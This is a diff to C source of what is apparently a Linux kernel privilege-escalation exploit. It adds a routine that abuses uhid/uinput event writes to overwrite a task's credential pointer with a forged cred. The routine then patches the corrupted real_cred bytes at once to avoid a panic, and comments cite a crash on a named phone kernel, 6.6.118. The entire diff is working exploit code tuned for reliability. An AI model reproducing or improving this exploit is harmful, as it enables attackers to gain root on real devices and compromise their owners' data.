@@ -2985,6 +2985,105 @@ out:
     return rc;
 }
 
+/* EV_ABS store on an explicit uinput axis.  "slow" keeps the settle
+ * sleeps; "fast" is for the real_cred repair where the task's real_cred
+ * is temporarily non-canonical and any extra syscall/sleep widens the
+ * panic window. */
+static int uchain_abs_slow(struct pchain *pc, unsigned axis,
+                           unsigned long long target, int evalue)
+{
+    unsigned char *pl = malloc(4096);
+    unsigned long long scratch = pc->base + UHID_DATA_OFF + C_OFF_SCRATCH;
+    int rc = -1;
+
+    if (!pl)
+        return -1;
+    if (!g_uchain || !pc->started || axis > ABS_MAX)
+        goto out;
+    build_chain_payload_ex(pl, pc->base, pc->slide, target, scratch,
+                           EV_ABS, axis, evalue, axis);
+    if (uhid_input2(pc->a->fd, pl, 1) < 0)
+        goto out;
+    usleep(1000);
+    if (uinput_send(EV_ABS, axis, evalue) < 0)
+        goto out;
+    usleep(1000);
+    g_abs_val[axis] = evalue;
+    rc = 0;
+out:
+    free(pl);
+    return rc;
+}
+
+/* Swap task->cred to the forged cred and restore real_cred[6..7] before
+ * returning.  The EV_PWR store at cred-2 temporarily overwrites the top
+ * two bytes of real_cred with its type word (0x0016).  The previous path
+ * then slept 1ms twice and called getuid()/printf()/PLOG() before the
+ * repair; on Ace 6 (6.6.118) a preemption in that 2ms window crashed the
+ * kernel.  Here the repair EV_ABS write runs immediately after the swap
+ * write, with no sleep or logging in between. */
+static int uchain_cred_swap(struct pchain *pc, unsigned long long task,
+                            unsigned long long fake)
+{
+    unsigned long long scratch = pc->base + UHID_DATA_OFF + C_OFF_SCRATCH;
+    int repair = (int)((((unsigned long long)fake & 0xffffULL) << 16) |
+                       0xffffULL);
+    unsigned axis = ~0u;
+    unsigned char *pl;
+    int rc = -1;
+
+    if (!g_uchain || !pc->started || !g_nabs)
+        return -1;
+    for (unsigned k = 0; k < g_nabs; k++) {
+        unsigned a = g_abs_axis[(g_abs_rot + k) % g_nabs];
+
+        if (g_abs_val[a] != repair) {
+            axis = a;
+            g_abs_rot = (g_abs_rot + k + 1) % g_nabs;
+            break;
+        }
+    }
+    if (axis == ~0u) {
+        axis = g_abs_axis[g_abs_rot % g_nabs];
+        if (uchain_abs_slow(pc, axis, scratch,
+                            repair ^ 0x5a5a5a5a) < 0)
+            return -1;
+        g_abs_rot = (g_abs_rot + 1) % g_nabs;
+    }
+    pl = malloc(4096);
+    if (!pl)
+        return -1;
+
+    build_chain_payload(pl, pc->base, pc->slide, task + TS_OFF_CRED - 2,
+                        task + TS_OFF_CRED - 2, EV_PWR,
+                        (unsigned)(fake & 0xffff),
+                        (int)((fake >> 16) & 0xffffffff));
+    if (uhid_input2(pc->a->fd, pl, 1) < 0)
+        goto out;
+    usleep(1000); /* before the corrupting write: cred is still valid */
+    if (uinput_send(EV_PWR, (unsigned)(fake & 0xffff),
+                    (int)((fake >> 16) & 0xffffffff)) < 0)
+        goto out;
+
+    /* The task's real_cred is non-canonical from here on.  Rebuild the
+     * anchor and inject the repair EV_ABS immediately. */
+    build_chain_payload_ex(pl, pc->base, pc->slide,
+                           task + TS_OFF_REAL_CRED + 6, scratch,
+                           EV_ABS, axis, repair, axis);
+    if (uhid_input2(pc->a->fd, pl, 1) < 0)
+        goto out;
+    for (int tries = 0; tries < 3; tries++) {
+        if (uinput_send(EV_ABS, axis, repair) == 0) {
+            g_abs_val[axis] = repair;
+            rc = 0;
+            goto out;
+        }
+    }
+out:
+    free(pl);
+    return rc;
+}
+
 /* 4-byte EV_ABS store at a kernel object whose +12 dword is non-zero.
  *
  * input_handle_abs_event() defuzzes before storing: it reads the fuzz dword
@@ -4909,9 +5008,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 int wrote = 0;
 
                 if (g_uchain && !ufail)
-                    wrote = uchain_re(&pa, task + TS_OFF_CRED - 2, EV_PWR,
-                                      (unsigned)(fake & 0xffff),
-                                      (int)((fake >> 16) & 0xffffffff)) == 0;
+                    wrote = uchain_cred_swap(&pa, task, fake) == 0;
                 else if (pc_write(&pa, task + TS_OFF_CRED - 2,
                                   (unsigned)(fake & 0xffff),
                                   (int)((fake >> 16) & 0xffffffff),
